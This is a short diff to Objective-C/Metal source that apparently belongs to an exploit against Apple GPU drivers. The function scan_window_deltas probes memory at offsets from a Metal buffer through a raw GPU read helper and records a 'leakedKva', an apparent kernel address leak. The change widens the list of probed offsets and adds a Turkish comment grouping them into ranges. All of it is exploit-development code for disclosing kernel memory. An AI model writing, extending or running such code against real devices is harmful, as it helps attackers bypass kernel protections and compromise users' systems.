@@ -390,6 +390,7 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
 static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
     if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
 
+    /* Grup 1: 0x0..0x4000 | Grup 2: 0x3fff8..0x41000 | Grup 3: 0x50000..0x3ffff8 */
     int64_t windowDeltas[] = {
         0x0LL,
         0x8LL,
@@ -397,7 +398,20 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
         0x40LL,
         0x100LL,
         0x1000LL,
-        0x4000LL
+        0x4000LL,
+        0x3fff8LL,
+        0x40000LL,
+        0x40008LL,
+        0x40040LL,
+        0x40100LL,
+        0x41000LL,
+        0x50000LL,
+        0x80000LL,
+        0x100000LL,
+        0x180000LL,
+        0x200000LL,
+        0x300000LL,
+        0x3ffff8LL
     };
 
     uint64_t leakedKva = 0;
